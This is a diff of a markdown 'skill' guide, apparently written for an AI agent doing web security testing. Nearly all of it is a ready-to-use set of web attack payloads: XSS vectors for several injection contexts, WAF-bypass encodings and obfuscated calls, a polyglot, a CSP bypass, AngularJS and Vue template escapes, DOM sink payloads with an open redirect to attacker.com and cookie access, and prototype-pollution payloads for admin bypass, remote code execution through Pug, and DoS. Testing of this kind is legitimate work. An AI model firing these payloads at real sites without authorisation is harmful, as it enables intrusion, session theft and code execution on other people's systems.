@@ -27,6 +27,7 @@ Use this skill when: input is reflected in HTML responses, JavaScript bundles co
 ### 1.2 Context-Specific Payloads
 
 **HTML context** (`<div>INJECTION</div>`):
+
 ```html
 <script>alert(document.domain)</script>
 <img src=x onerror=alert(document.domain)>
@@ -37,6 +38,7 @@ Use this skill when: input is reflected in HTML responses, JavaScript bundles co
 ```
 
 **Attribute context** (`value="INJECTION"`):
+
 ```html
 "><script>alert(1)</script>
 " autofocus onfocus=alert(1) x="
@@ -45,6 +47,7 @@ Use this skill when: input is reflected in HTML responses, JavaScript bundles co
 ```
 
 **JavaScript context** (`var x='INJECTION'`):
+
 ```javascript
 '-alert(1)-'
 ';alert(1)//
@@ -53,7 +56,8 @@ Use this skill when: input is reflected in HTML responses, JavaScript bundles co
 ```
 
 **URL context** (`href="INJECTION"`):
-```
+
+```html
 javascript:alert(1)
 data:text/html,<script>alert(1)</script>
 ```
@@ -61,6 +65,7 @@ data:text/html,<script>alert(1)</script>
 ### 1.3 WAF Bypass Techniques
 
 **Case mutation and tag breaking:**
+
 ```html
 <ScRiPt>alert(1)</sCrIpT>
 <img/src=x/onerror=alert(1)>
@@ -68,7 +73,8 @@ data:text/html,<script>alert(1)</script>
 ```
 
 **Encoding chains:**
-```
+
+```html
 %3Cscript%3Ealert(1)%3C/script%3E          (URL encode)
 %253Cscript%253Ealert(1)%253C/script%253E    (double encode)
 &#60;script&#62;alert(1)&#60;/script&#62;    (HTML decimal)
@@ -77,19 +83,22 @@ data:text/html,<script>alert(1)</script>
 ```
 
 **No parentheses/spaces:**
+
 ```html
 <img src=x onerror=alert`1`>
 <svg onload=alert&lpar;1&rpar;>
 ```
 
 **Alternative tags (bypass onclick/onerror/onload filters):**
-```
+
+```text
 onpointerrawupdate, onauxclick, onformdata, onbeforetoggle
 onpointerenter, ontoggle, onpointerover, onsecuritypolicyviolation
 onanimationend, ontransitionend, onwheel, ongotpointercapture
 ```
 
 **Advanced WAF bypass:**
+
 ```html
 <!-- Constructor obfuscation via octal escape -->
 <svg onload="[]['\146\151\154\164\145\162']['\143\157\156\163\164\162\165\143\164\157\162']('\141\154\145\162\164\50\61\51')()">
@@ -108,11 +117,13 @@ onanimationend, ontransitionend, onwheel, ongotpointercapture
 ```
 
 **Polyglot (multi-context):**
-```
+
+```html
 jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
 ```
 
 **CSP bypass via JSONP/Angular:**
+
 ```html
 <script src="/api/jsonp?callback=alert"></script>
 ```
@@ -120,14 +131,16 @@ jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</
 ### 1.4 Framework Template Injection
 
 **AngularJS sandbox bypass:**
-```
+
+```json
 {{constructor.constructor('alert(1)')()}}
 {{'a'.constructor.prototype.charAt=[].join;$eval('x=alert(1)');}}
 {{$on.constructor('alert(1)')()}}
 ```
 
 **Vue.js:**
-```
+
+```json
 {{$eval.constructor('alert(1)')()}}
 ```
 
@@ -168,7 +181,7 @@ jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</
 
 ### 2.2 Attacker-Controlled Sources
 
-```
+```javascript
 location.hash          # Not sent to server
 location.search        # ?param=payload
 location.pathname      # /path/payload
@@ -181,29 +194,34 @@ localStorage           # If attacker controlled it previously
 ### 2.3 Sink-Specific Payloads
 
 **innerHTML/outerHTML:**
-```
+
+```html
 #<img src=x onerror=alert(document.domain)>
 ?q=<svg/onload=alert(1)>
 ```
 
 **eval/Function:**
-```
+
+```javascript
 #alert(document.cookie)
 ?input=');alert(1)//
 ```
 
 **location sinks:**
-```
+
+```javascript
 ?next=javascript:alert(document.domain)
 ?redirect=//attacker.com
 ```
 
 **jQuery selector injection:**
-```
+
+```html
 #<img src=x onerror=alert(1)>
 ```
 
 **postMessage:**
+
 ```javascript
 // From attacker page:
 targetWindow.postMessage('<img src=x onerror=alert(1)>', '*')
@@ -241,13 +259,15 @@ Injecting properties into `Object.prototype` via `__proto__` or `constructor.pro
 ### 3.2 Detection Payloads
 
 **Query params (client-side):**
-```
+
+```python
 ?__proto__[ppcanary]=polluted
 ?constructor.prototype.ppcanary=polluted
 ?__proto__[constructor][prototype][ppcanary]=polluted
 ```
 
 **JSON body (server-side):**
+
 ```json
 {"__proto__": {"ppcanary": "polluted"}}
 {"constructor": {"prototype": {"ppcanary": "polluted"}}}
@@ -258,6 +278,7 @@ If `ppcanary` appears in unrelated objects in the response, pollution is confirm
 ### 3.3 Escalation
 
 **Auth bypass:**
+
 ```json
 {"__proto__": {"isAdmin": true}}
 {"__proto__": {"role": "admin"}}
@@ -265,6 +286,7 @@ If `ppcanary` appears in unrelated objects in the response, pollution is confirm
 ```
 
 **RCE via template engine gadgets:**
+
 ```json
 // Pug:
 {"__proto__": {"block": {"type": "Text", "val": "require('child_process').execSync('id')"}}}
@@ -275,11 +297,13 @@ If `ppcanary` appears in unrelated objects in the response, pollution is confirm
 ```
 
 **XSS via client-side gadgets:**
-```
+
+```html
 ?__proto__[innerHTML]=<img/src/onerror=alert(1)>
 ```
 
 **DoS:**
+
 ```json
 {"__proto__": {"toString": null}}
 {"__proto__": {"valueOf": null}}
